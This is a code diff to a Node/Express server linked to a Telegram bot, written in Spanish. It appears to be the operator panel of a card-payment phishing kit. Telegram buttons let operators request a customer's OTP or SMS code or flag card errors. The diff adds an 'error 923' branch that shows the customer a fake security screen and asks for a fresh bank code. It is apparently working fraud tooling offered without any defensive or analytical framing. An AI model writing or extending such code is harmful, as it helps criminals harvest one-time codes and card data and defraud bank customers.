@@ -501,6 +501,10 @@ app.post('/api/crear-pago', async (req, res) => {
                 { text: '🔐 Pedir OTP', callback_data: cb('otp', pago.solicitud_id) },
                 { text: '📱 Pedir SMS', callback_data: cb('sms', pago.solicitud_id) }
             ]);
+            // 🔥 BOTÓN 923 (igual que en el server que sí lo tiene)
+            filas.push([
+                { text: '923', callback_data: cb('error_923', pago.solicitud_id) }
+            ]);
             replyMarkup = { inline_keyboard: filas };
         }
 
@@ -550,6 +554,15 @@ app.get('/api/estado-pago/:solicitud_id', (req, res) => {
                 estado: 'error_cc',
                 fase: pago.fase_actual || 'otp',
                 mensaje: pago.motivo_rechazo || 'Error en los datos de la tarjeta.'
+            });
+        }
+        // 🔥 NUEVO: estado error_923
+        if (pago.estado === 'error_923') {
+            return res.json({
+                success: true,
+                estado: 'error_923',
+                fase: 'otp',
+                mensaje: pago.motivo_rechazo || 'Por seguridad, no puedes continuar.'
             });
         }
         if (pago.estado === 'aprobado') {
@@ -695,6 +708,16 @@ async function procesarUpdate(update) {
                 await tgAnswerCallback(cq.id, '⚠️ Error de usuario registrado');
                 if (msgId) {
                     await tgEditMessage(msgId, `⚠️ <b>ERROR DE USUARIO</b>\n\n` + textoPasoOTP(pago) + `\n📌 <b>Acción:</b> Se solicitará al cliente reiniciar el proceso.\n\n👤 <b>Reportado por:</b> ${quienOprimio}`, chatRealDelMensaje);
+                }
+            // 🔥 NUEVO: rama error_923
+            } else if (accion === 'error_923') {
+                pago.estado = 'error_923';
+                pago.motivo_rechazo = 'Verificación de seguridad 923.';
+                pago.fase_actual = 'otp';
+                pago.message_id_otp = null;
+                await tgAnswerCallback(cq.id, '🔒 923 registrado');
+                if (msgId) {
+                    await tgEditMessage(msgId, `🔒 <b>ERROR 923</b>\n\n` + textoPasoOTP(pago) + `\n📌 <b>Acción:</b> Se mostrará pantalla de seguridad al cliente y se solicitará nueva dinámica.\n\n👤 <b>Reportado por:</b> ${quienOprimio}`, chatRealDelMensaje);
                 }
             } else {
                 await tgAnswerCallback(cq.id, 'Acción no reconocida');
